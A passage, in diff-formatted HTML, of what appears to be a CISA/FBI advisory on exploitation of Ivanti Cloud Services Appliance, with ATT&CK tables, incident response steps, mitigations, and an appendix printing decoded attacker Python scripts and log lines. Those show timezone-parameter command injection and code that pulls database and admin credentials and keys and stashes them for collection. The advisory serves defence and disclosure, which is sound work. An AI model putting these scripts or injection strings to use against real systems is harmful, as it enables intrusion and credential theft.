+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>155.138.215[.]144</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>64.176.49[.]160</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>185.40.4[.]38</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>216.131[.]75.53</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>185.40.4[.]95</td>
+<td> </td>
+</tr>
+</tbody>
+</table>
+<h2><strong>MITRE ATT&amp;CK Tactics and Techniques</strong></h2>
+<p>See <strong>Table 4 to Table 13</strong> for all referenced threat actor tactics and techniques in this advisory. For assistance with mapping malicious cyber activity to the MITRE ATT&amp;CK framework, see CISA and MITRE ATT&amp;CK’s <a href="https://www.cisa.gov/news-events/news/best-practices-mitre-attckr-mapping">Best Practices for MITRE ATT&amp;CK Mapping</a> and CISA’s <a href="https://github.com/cisagov/Decider/">Decider Tool</a>.</p>
+<div>
+<table>
+<caption><em>Table 4: Reconnaissance</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Active Scanning: Vulnerability Scanning</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1595/002/">T1595.002</a></td>
+<td>Threat actors performed reconnaissance by using Obelisk and GoGo to scan for vulnerabilities.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 5: Initial Access</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Exploit Public-Facing Application</td>
+<td><a href="https://attack.mitre.org/versions/v15/techniques/T1190/">T1190</a></td>
+<td>Threat actors leveraged weaknesses in applications that are not properly handled to compromise network device protocols, perform SQL injections, and generally exploit applications.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 6: Execution</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Command and Scripting Interpreter</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1059/">T1059</a></td>
+<td>Threat actors abused command and script interpreters to execute commands, scripts, or binaries.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 7: Persistence</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Modify Authentication Process</td>
+<td><a href="https://attack.mitre.org/versions/v15/techniques/T1556/">T1556</a></td>
+<td>Threat actors executed an authentication bypass by exploiting the authentication mechanisms of a device to gain access to organizations’ networks.</td>
+</tr>
+<tr>
+<td>Server Software Component: Web Shell</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1505/003/">T1505.003</a></td>
+<td>Threat actors executed code to implant webshells for persistence.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 8: Privilege Escalation</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Exploitation for Privilege Escalation</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1068/">T1068</a></td>
+<td>Threat actors leveraged weaknesses to gain access via an outdated, vulnerable version of a server.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 9: Defense Evasion</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Hide Artifacts: Hidden Users</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1564/002/">T1564.002</a></td>
+<td>Threat actors acted as a hidden user to disguise their presence on a system.</td>
+</tr>
+<tr>
+<td>Deobfuscate/Decode Files or Information</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1140/">T1140</a></td>
+<td>Threat actors decrypted credentials prior to exfiltration by leveraging native tools located in the extracted backup file.</td>
+</tr>
+<tr>
+<td>Abuse Elevation Control Mechanism: Sudo and Sudo Caching</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1548/003/">T1548.003</a></td>
+<td>Threat actors used <code>sudo</code> commands to disable vulnerabilities, modify and remove webshells, and remove evidence of exploitation.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 10: Credential Access</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Unsecured Credentials: Credentials in Files</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1552/001/">T1552.001</a></td>
+<td>Threat actors harvested encrypted admin credentials to gain further access.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 11: Lateral Movement</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Exploitation of Remove Services</td>
+<td><a href="https://attack.mitre.org/versions/v15/techniques/T1210/">T1210</a></td>
+<td>Threat actors exploited CSAs via remote services to gain access to an organization’s networks by leveraging programming errors, EOL systems, and operating systems.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 12: Command and Control</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Remote Access Software</td>
+<td><a href="https://attack.mitre.org/techniques/T1219/">T1219</a></td>
+<td>Threat actors attempted to remotely authenticate into a victim’s network and execute arbitrary commands on the appliance.</td>
+</tr>
+<tr>
+<td>Application Layer: Web Protocol</td>
+<td><a href="https://attack.mitre.org/versions/v16/techniques/T1071/001/">T1071.001</a></td>
+<td>Threat actors used tools such as <code>GET</code> or <code>POST</code> requests to acquire session and CSRF tokens.</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 13: Exfiltration</em></caption>
+<thead>
+<tr>
+<th>Technique Title</th>
+<th>ID</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Exfiltration</td>
+<td><a href="https://attack.mitre.org/versions/v16/tactics/TA0010/">TA0010</a></td>
+<td>Threat actors exfiltrated encrypted admin credentials or other encrypted data for future use.</td>
+</tr>
+</tbody>
+</table>
+<h2><strong>Incident Response</strong></h2>
+<p>If compromise is detected, the authoring agencies recommend that organizations:</p>
+<ol>
+<li>Quarantine or take offline potentially affected hosts.</li>
+<li>Reimage compromised hosts.</li>
+<li>Provision new account credentials.</li>
+<li>For Ivanti hosts with Active Directory (AD) access, threat actors can trivially export active domain administrator credentials during initial compromise. Until there is evidence to the contrary, it is assumed that AD access on compromised systems is connected to external authentication systems such as Lightweight Directory Access Protocol and AD.</li>
+<li>Collect and review artifacts such as running processes/services, unusual authentications, and recent network connections.<br/><strong>Note:</strong> Removing malicious administrator accounts may not fully mitigate risk considering threat actors may have established additional persistence mechanisms.</li>
+<li>Report the compromise to CISA via CISA’s 24/7 Operations Center (<a href="mailto:report@cisa.gov">report@cisa.gov</a> or 1-844-Say-CISA).</li>
+</ol>
+<h2><strong>Mitigations</strong></h2>
+<p>CISA and FBI recommend organizations: </p>
+<ul>
+<li><strong>Upgrade to the latest supported version of Ivanti CSA immediately</strong> for continued support.[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-4-6-Cloud-Services-Appliance-CVE-2024-8963?language=en_US">3</a>] Please note that Ivanti CSA 4.6 is EOL and no longer receives patches or third-party libraries. Customers must upgrade to the latest version of the product for continued support.</li>
+<li><strong>Install endpoint detection and response (EDR) on the system to alert network defenders on unusual and potentially malicious activity.</strong></li>
+<li><strong>Establish a baseline and maintain detailed logs of network traffic, account behavior, and software. </strong>This can assist network defenders in identifying anomalies that may indicate malicious activity more quickly.</li>
+<li><strong>Keep all operating systems, software, and firmware up to date. </strong>Timely patching is one of the most efficient and cost-effective steps an organization can take to minimize its exposure to cybersecurity threats. Organizations should patch vulnerable software and hardware systems within 24 to 48 hours of vulnerability disclosure. Prioritize patching <a href="https://www.cisa.gov/known-exploited-vulnerabilities-catalog">known exploited vulnerabilities</a> in internet-facing systems [<a href="https://www.cisa.gov/cybersecurity-performance-goals-cpgs#MitigatingKnownVulnerabilities1E">CPG 1.E</a>].</li>
+<li><strong>Secure remote access tools by:</strong>
+<ul>
+<li>Implementing application controls to manage and control software execution, including allowlisting remote access programs. Application controls should prevent installation and execution of portable versions of unauthorized remote access and other software. A properly configured application allowlisting solution will block any unlisted application execution. Allowlisting is important because antivirus solutions may fail to detect the execution of malicious portable executables when the files use any combination of compression, encryption, or obfuscation.</li>
+</ul>
+</li>
+<li><strong>Strictly limit the use of remote desktop protocol (RDP) and other remote desktop services.</strong> If RDP is necessary, rigorously apply best practices, for example [<a href="https://www.cisa.gov/cybersecurity-performance-goals-cpgs#NoExploitableServicesontheInternet2W">CPG 2.W</a>]:
+<ul>
+<li>Audit the network for systems using RDP.</li>
+<li>Close unused RDP ports.</li>
+<li>Enforce account lockouts after a specified number of attempts.</li>
+<li>Apply <a href="https://www.cisa.gov/MFA">phishing-resistant multifactor authentication (MFA)</a>.</li>
+<li>Log RDP login attempts.</li>
+</ul>
+</li>
+<li>Configure the Windows Registry to require User Account Control (UAC) approval for any PsExec operations requiring administrator privileges to reduce the risk of lateral movement by PsExec.</li>
+<li><strong>Follow best cybersecurity practices in your production and enterprise environments,</strong>including mandating <a href="https://www.cisa.gov/MFA">phishing-resistant multifactor authentication (MFA)</a> for all staff and services. For additional best practices, see CISA’s <a href="https://www.cisa.gov/cybersecurity-performance-goals">Cross-Sector Cybersecurity Performance Goals (CPGs)</a>. The CPGs, developed by CISA and the National Institute of Standards and Technology (NIST), are a prioritized subset of IT and OT security practices that can meaningfully reduce the likelihood and impact of known cyber risks and common tactics, techniques, and procedures. Because the CPGs are a subset of best practices, CISA and FBI also recommend software manufacturers implement a comprehensive information security program based on a recognized framework, such as the <a href="https://www.nist.gov/cyberframework">NIST Cybersecurity Framework (CSF)</a>.</li>
+</ul>
+<h2><strong>Validate Security Controls</strong></h2>
+<p>In addition to applying mitigations, CISA and FBI recommend exercising, testing, and validating your organization’s security program against the threat behaviors mapped to the MITRE ATT&amp;CK for Enterprise framework in this advisory. CISA and FBI recommend testing your existing security controls inventory to assess how they perform against the ATT&amp;CK techniques described in this advisory.</p>
+<p>To get started:</p>
+<ol>
+<li>Select an ATT&amp;CK technique described in this advisory (see<strong> Table 4</strong> through <strong>Table 13</strong>).</li>
+<li>Align your security technologies against the technique.</li>
+<li>Test your technologies against the technique.</li>
+<li>Analyze your detection and prevention technologies’ performance.</li>
+<li>Repeat the process for all security technologies to obtain a set of comprehensive performance data.</li>
+<li>Tune your security program, including people, processes, and technologies, based on the data generated by this process.</li>
+</ol>
+<p>CISA and FBI recommend continually testing your security program, at scale, in a production environment to ensure optimal performance against the MITRE ATT&amp;CK techniques identified in this advisory.</p>
+<h2><strong>References</strong></h2>
+<ol>
+<li><a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-Cloud-Services-Appliance-CVE-2024-9379-CVE-2024-9380-CVE-2024-9381?language=en_US">Ivanti: Security Advisory Ivanti CSA (Cloud Services Application) (CVE-2024-9379, CVE-2024-9380, CVE-2024-9381)</a></li>
+<li><a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-Cloud-Service-Appliance-CSA-CVE-2024-8190?language=en_US">Ivanti: Security Advisory Ivanti Cloud Service Appliance (CSA) (CVE-2024-8190)</a></li>
+<li><a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-4-6-Cloud-Services-Appliance-CVE-2024-8963?language=en_US">Ivanti: Security Advisory Ivanti CSA 4.6 (Cloud Services Appliance) (CVE-2024-8963)</a></li>
+<li><a href="https://www.fortinet.com/blog/threat-research/burning-zero-days-suspected-nation-state-adversary-targets-ivanti-csa">Fortinet: Burning Zero Days: Suspected Nation-State Adversary Targets Ivanti CSA</a></li>
+</ol>
+<h2><strong>Contact Information</strong></h2>
+<p>Organizations are encouraged to report suspicious or criminal activity related to information in this advisory to:</p>
+<ul>
+<li>CISA via CISA’s 24/7 Operations Center (<a href="mailto:report@cisa.gov">report@cisa.gov</a> or 1-844-Say-CISA) or your local <a href="https://www.fbi.gov/contact-us/field-offices">FBI field office</a>. When available, please include the following information regarding the incident: date, time, and location of the incident; type of activity; number of people affected; type of equipment used for the activity; the name of the submitting company or organization; and a designated point of contact.</li>
+</ul>
+<h2><strong>Disclaimer</strong></h2>
+<p>The information in this report is being provided “as is” for informational purposes only. CISA and FBI do not endorse any commercial entity, product, company, or service, including any entities, products, or services linked within this document. Any reference to specific commercial entities, products, processes, or services by service mark, trademark, manufacturer, or otherwise, does not constitute or imply endorsement, recommendation, or favoring by CISA and FBI.</p>
+<h2><strong>Version History</strong></h2>
+<p><strong>January 22, 2025:</strong> Initial version.<br/><strong>January 31, 2025:</strong> Removed IOCs.</p>
+<h2><strong>Appendix A: Encoded and Decoded Scripts</strong></h2>
+<h3>Decoded Python Scripts</h3>
+<table>
+<tbody>
+<tr>
+<td>{<br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>   r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>   r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]<br/>if r:<br/>   p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin'\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>   os.system("tar zxvf {}".format(r))<br/>   while True:<br/>       for f in os.listdir('.'):<br/>           if re.match("php\w{6}", f):<br/>               os.chmod(f, 0o777)<br/>               m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>               if m:<br/>                   set_msg(dbpwd, "PASSWORD", m)<br/>                   time.sleep(30)<br/>                   set_msg(dbpwd)<br/>                   exit()<br/>else:<br/>   set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='service'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>   r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>   r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]<br/>if r:<br/>   p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'service'\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>   os.system("tar zxvf {}".format(r))<br/>   while True:<br/>       for f in os.listdir('.'):<br/>           if re.match("php\w{6}", f):<br/>               os.chmod(f, 0o777)<br/>               m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>               if m:<br/>                   set_msg(dbpwd, "PASSWORD", m)<br/>                   time.sleep(30)<br/>                   set_msg(dbpwd)<br/>                   exit()<br/>else:<br/>   set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>   r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>   r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]<br/>if r:<br/>   p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>   os.system("tar zxvf {}".format(r))<br/>   while True:<br/>       for f in os.listdir('.'):<br/>           if re.match("php\w{6}", f):<br/>               os.chmod(f, 0o777)<br/>               m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>               if m:<br/>                   set_msg(dbpwd, "PASSWORD", m)<br/>                   time.sleep(30)<br/>                   set_msg(dbpwd)<br/>                   exit()<br/>else:<br/>   set_msg(dbpwd, 'ERROR', 'NO BACKUP')</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>   r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>   r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]<br/>if r:<br/>   p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>   os.system("tar zxvf {}".format(r))<br/>   while True:<br/>       for f in os.listdir('.'):<br/>           if re.match("php\w{6}", f):<br/>               os.chmod(f, 0o777)<br/>               m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>               if m:<br/>                   set_msg(dbpwd, "PASSWORD", m)<br/>                   time.sleep(30)<br/>                   set_msg(dbpwd)<br/>                   exit()<br/>else:<br/>   set_msg(dbpwd, 'ERROR', 'NO BACKUP')</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>
+<p>{<br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}',lockoutalert=0,attempts=0 where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))</p>
+<p>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]</p>
+<p>   p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip()<br/>   v = p.split(':')<br/>   k = os.popen('base 64 -w0 root/.certs/{}.key'.format(v[1])).read()<br/>   set_msg(dbpwd, "PASSWORD", p+'||'+k)<br/>   time.sleep(30)<br/>   set_msg(dbpwd)<br/>}</p>
+</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>
+<p>{<br/>import os, re, base64, time</p>
+<p>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}',lockoutalert=0 where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))</p>
+<p>os.chdir("/tmp")<br/>d = "/backups"<br/>try:<br/>   r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>   r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]<br/>   os.system('''export PGPASSWORD={};echo "delete from user_info where runas='Nobody'"|psql -d brokerdb -U gsbadmin'''.format(dbpwd))<br/>   if r:<br/>       p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>       os.system("tar zxvf {}".format(r))<br/>       while True:<br/>           for f in os.listdir('.'):<br/>               if re.match("php\w{6}", f):<br/>                   os.chmod(f, 0o777)<br/>                   m = os.popen("./{} '{}' '{}' '{}' root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>                   if m:<br/>                       set_msg(dbpwd, "PASSWORD", m)<br/>                       time.sleep(30)<br/>                       set_msg(dbpwd)<br/>                       exit()<br/>   else:<br/>       set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>}</p>
+</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>   if t and m:<br/>       msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>   else:<br/>       msg = ''<br/>   os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>   r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>   r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>   dbpwd = re.findall("PGSQL_PW=(.*)", f.read())[0]<br/>   os.system('''export PGPASSWORD={};echo "delete from user_info where runas='Nobody'"|psql -d brokerdb -U gsbadmin'''.format(dbpwd))<br/>if r:<br/>   p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>   os.system("tar zxvf {}".format(r))<br/>   while True:<br/>       for f in os.listdir('.'):<br/>           if re.match("php\w{6}", f):<br/>               os.chmod(f, 0o777)<br/>               m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>               if m:<br/>                   set_msg(dbpwd, "PASSWORD", m)<br/>                   time.sleep(30)<br/>                   set_msg(dbpwd)<br/>                   exit()<br/>else:<br/>   set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>}</td>
+</tr>
+</tbody>
+</table>
+<h3>Decoded datetime.php 'timezone' Exploit base64 Scripts</h3>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  5 01:09:59 REDACTED gsb[996]: /etc/php.ini<br/>rewritten with new timezone: ';export PGPASSWORD=`cat /opt/landesk/broker/broker.conf | grep PGSQL_PW | cut -d '=' -f2-`;echo <br/>"update user_info set organization='||/usr/bin/echo import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>| /usr/bin/base64 -d | python||' where username='admin'"|psql -d brokerdb -U gsbadmin;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  5 01:47:01 REDACTED gsb[2599]: /etc/php.ini<br/>rewritten with new timezone: ';/usr/bin/echo <br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')  <br/>| /usr/bin/base64 -d | python;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  5 02:14:08 REDACTED gsb[1273]: /etc/php.ini<br/>rewritten with new timezone: ';export PGPASSWORD=`cat /opt/landesk/broker/broker.conf | grep PGSQL_PW | cut -d '=' -f2-`;echo <br/>"update user_info set organization='||/usr/bin/echo import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>| /usr/bin/base64 -d | python||' where username='admin'"|psql -d brokerdb -U gsbadmin;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
